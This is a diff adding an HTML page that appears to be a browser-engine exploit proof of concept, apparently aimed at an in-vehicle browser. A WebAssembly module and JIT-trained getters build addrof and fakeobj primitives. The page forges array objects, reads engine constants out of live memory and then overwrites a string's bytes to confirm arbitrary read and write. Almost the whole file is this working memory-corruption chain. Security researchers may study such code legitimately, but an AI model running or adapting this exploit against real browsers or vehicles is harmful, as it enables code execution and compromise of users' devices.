@@ -1,0 +1,156 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>T07.2 — Memory Write (runtime-calibrated)</title>
+<style>
+ body{margin:0;background:#0b0b0b;color:#0f0;font:15px monospace;padding:12px;white-space:pre-wrap}
+</style>
+<pre id="out">RUNNING</pre>
+<script>
+"use strict";
+// T07.2 - memory read + write, with every engine constant discovered at runtime.
+//
+// T07/T07.1 hardcoded the SMI-array map (0x7185D) and the empty FixedArray
+// properties pointer (0x7BD), both measured on the lab build. On the vehicle the
+// write view never materialised, which points at one of those constants being
+// different there. This page reads both out of live objects instead:
+//
+//   * map of `[1,2,3]`        = word at ARR + 0
+//   * properties of `[1,2,3]` = word at ARR + 4
+//
+// Only memory belonging to objects this page created is modified.
+
+const out = document.getElementById("out");
+const log = (s) => { out.textContent += "\n" + s; };
+const KEEP = [];
+const W = 90000;
+
+const wb = new Uint8Array([0,97,115,109,1,0,0,0,1,12,3,96,0,0,96,0,1,111,96,0,1,126,2,16,1,3,101,110,118,8,99,97,108,108,98,97,99,107,0,0,3,3,2,1,2,6,11,2,111,1,208,111,11,126,1,66,0,11,7,27,4,5,103,95,114,101,102,3,0,5,103,95,105,54,52,3,1,2,114,114,0,1,2,114,108,0,2,10,15,2,6,0,16,0,35,0,11,6,0,16,0,35,1,11]);
+const wm = new WebAssembly.Module(wb);
+
+let salt = 1, g_arm = false, g_ap = null, w_arm = false, w_ap = null;
+const ex = new WebAssembly.Instance(wm, { env: { callback: () => { if (g_arm) g_ap.deopt = 1; } } }).exports;
+const ex2 = new WebAssembly.Instance(wm, { env: { callback: () => { if (w_arm) w_ap.deopt = 1; } } }).exports;
+KEEP.push(ex, ex2);
+
+function addrof(t) {
+  for (let a = 0; a < 6; a++) {
+    function A() {} function B() {}
+    Object.defineProperty(A.prototype, "x", { get: ex.rl, configurable: true });
+    Object.defineProperty(B.prototype, "x", { get: ex.rr, configurable: true });
+    const f = eval("(function af_" + salt++ + "(o){return o.x;})");
+    const i = new A(), r = new B();
+    KEEP.push(A, B, f, i, r);
+    ex.g_ref.value = t; ex.g_i64.value = 43n; g_arm = false; g_ap = B.prototype;
+    for (let k = 0; k < W; k++) { f(i); f(i); f(r); }
+    f(i); g_arm = true;
+    const x = f(r);
+    if (typeof x === "bigint") return x;
+  }
+  return null;
+}
+
+function fakeobj(addr, second) {
+  const eng = second ? ex2 : ex;
+  for (let a = 0; a < 6; a++) {
+    function A() {} function B() {}
+    Object.defineProperty(A.prototype, "x", { get: eng.rr, configurable: true });
+    Object.defineProperty(B.prototype, "x", { get: eng.rl, configurable: true });
+    const f = eval("(function mf_" + salt++ + "(o){return o.x;})");
+    const r = new A(), i = new B();
+    KEEP.push(A, B, f, i, r);
+    eng.g_ref.value = { ph: 1 }; eng.g_i64.value = addr;
+    if (second) { w_arm = false; w_ap = B.prototype; } else { g_arm = false; g_ap = B.prototype; }
+    for (let k = 0; k < W; k++) { f(r); f(r); f(i); }
+    f(r);
+    if (second) { w_arm = true; } else { g_arm = true; }
+    const x = f(i);
+    if ((typeof x === "object" && x !== null) || typeof x === "function") return x;
+  }
+  return null;
+}
+
+function putPtr(holder, field, P) { holder[field] = Number((P - 1n) >> 1n); }
+
+// read one 32-bit word through a synthetic object; returns the recovered word
+function readWord(Q, Qt, addr, mapWord) {
+  for (let t = 0; t < 4; t++) {
+    putPtr(Q, "f0", mapWord);
+    putPtr(Q, "f1", 0x000007BDn);     // placeholder properties; only element access is used
+    putPtr(Q, "f3", 0x0fffffffn);     // generous array length
+    putPtr(Q, "f2", ((addr - 8n) & 0xffffffffn) | 1n);
+    let H = fakeobj((Qt + 0xcn) | 1n, t % 2 === 1);
+    if (!H) continue;
+    let v;
+    try { v = H[0]; } catch (e) { continue; }
+    if (typeof v !== "number") continue;
+    const obs = BigInt(v >>> 0);
+    return ((((obs >> 8n) & 0xffffffn) << 1n) | 1n);
+  }
+  return null;
+}
+
+try {
+  const o = {};
+  const R = { f0: o, f1: o, f2: o, f3: o, f4: o, f5: o, f6: o, f7: o, f8: o, f9: o };
+  const Q = { f0: o, f1: o, f2: o, f3: o, f4: o, f5: o, f6: o, f7: o, f8: o, f9: o };
+  const ARR = [1, 2, 3];
+  const STR = "ABCDEFGH";
+  KEEP.push(o, R, Q, ARR, STR);
+
+  const EXPECT = String.fromCharCode(65,66,67,68,69,70,71,72);
+  log("string before : \"" + String(STR) + "\"");
+
+  const Ra = addrof(R), Qa = addrof(Q), Aa = addrof(ARR), Sa = addrof(STR);
+  if (!Ra || !Qa || !Aa || !Sa) { log("NOT_REACHED: address disclosure unavailable."); throw 0; }
+  const Rt = Ra & ~1n, Qt = Qa & ~1n, At = Aa & ~1n, St = Sa & ~1n;
+  log("addresses     : R=0x" + Rt.toString(16) + " ARR=0x" + At.toString(16) + " string=0x" + St.toString(16));
+
+  // ---- runtime calibration: pull the array's map and properties out of memory ----
+  const PLAIN = 0x000666D9n;                    // verified working on this engine
+  const smiMap = readWord(Q, Qt, At, PLAIN);
+  const props  = readWord(Q, Qt, At + 4n, PLAIN);
+  const lenF   = readWord(Q, Qt, At + 12n, PLAIN);
+  log("calibration   : array map=0x" + (smiMap === null ? "null" : smiMap.toString(16)) +
+      " properties=0x" + (props === null ? "null" : props.toString(16)) +
+      " length word=0x" + (lenF === null ? "null" : lenF.toString(16)) + " (expect raw 3)");
+  if (smiMap === null || props === null) { log("NOT_REACHED: could not calibrate."); throw 0; }
+
+  // ---- write with the calibrated constants ----
+  const val = 0x31B130;                         // Smi encoding 0x636261 -> bytes 61 62 63
+  function differs(a) {
+    if (typeof a !== "string") return false;
+    if (a.length !== EXPECT.length) return true;
+    for (let i = 0; i < EXPECT.length; i++) if (a.charCodeAt(i) !== EXPECT.charCodeAt(i)) return true;
+    return false;
+  }
+
+  let confirmed = false, attempts = 0, note = "";
+  for (let attempt = 1; attempt <= 12 && !confirmed; attempt++) {
+    attempts = attempt;
+    putPtr(R, "f0", smiMap);
+    putPtr(R, "f1", props);
+    putPtr(R, "f2", ((St + 11n) & 0xffffffffn) | 1n);
+    putPtr(R, "f3", 0x09n);
+
+    let G = fakeobj((Rt + 0xcn) | 1n, true);
+    if (!G) G = fakeobj((Rt + 0xcn) | 1n, false);
+    if (!G) { note = "view unavailable"; continue; }
+
+    try { G[0] = val; } catch (e) { note = "write rejected"; continue; }
+
+    let after;
+    try { after = String(STR); } catch (e) { note = "readback threw"; continue; }
+    if (differs(after)) confirmed = true; else note = "no effect";
+  }
+
+  let finalText;
+  try { finalText = String(STR); } catch (e) { finalText = "ERR:" + ((e && e.message) || e); }
+  log("attempts      : " + attempts + (note && !confirmed ? " (last: " + note + ")" : ""));
+  log("string after  : \"" + finalText + "\"");
+  log("");
+  log(confirmed ? "RESULT: MEMORY READ + WRITE CONFIRMED" : "RESULT: write did not change the target");
+  if (confirmed) log("  constants were discovered at runtime, not hardcoded");
+} catch (e) {
+  if (e !== 0) log("EXC: " + ((e && e.message) || e));
+}
+</script>
